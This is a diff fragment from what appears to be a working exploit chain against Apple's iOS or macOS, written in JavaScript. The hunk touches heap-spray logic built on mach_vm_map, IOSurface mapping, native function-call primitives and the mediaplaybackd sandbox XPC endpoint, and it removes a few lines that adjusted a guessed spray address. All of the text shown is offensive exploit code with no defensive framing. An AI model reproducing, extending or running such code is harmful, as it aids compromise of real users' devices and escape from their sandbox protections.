@@ -7063,10 +7063,6 @@
     kr = mach_vm_map(mach_task_self(), spray_address_ptr, spray_sz, 0n, VM_FLAGS_ANYWHERE, spray_memory_object, 0n, 1n, (VM_PROT_DEFAULT << 32n) + VM_PROT_DEFAULT, VM_INHERIT_NONE);
     assert(kr == KERN_SUCCESS);
     let spray_address = uread64(spray_address_ptr);
-    // Update guess_address to match actual spray address in remote process
-    // Both local and remote map the same memory object, so addresses should align
-    guess_address = spray_address + 0x110n;
-    LOG(`[DIAG] spray_guess_address: updated guess_address to ${guess_address.hex()} based on actual spray at ${spray_address.hex()}`);
     reset_nativefcall(surface, nativefcall_remote);
     map_iosurface(surface);
     let endpoint_name = get_cstring("com.apple.coremedia.mediaplaybackd.sandboxserver.xpc");
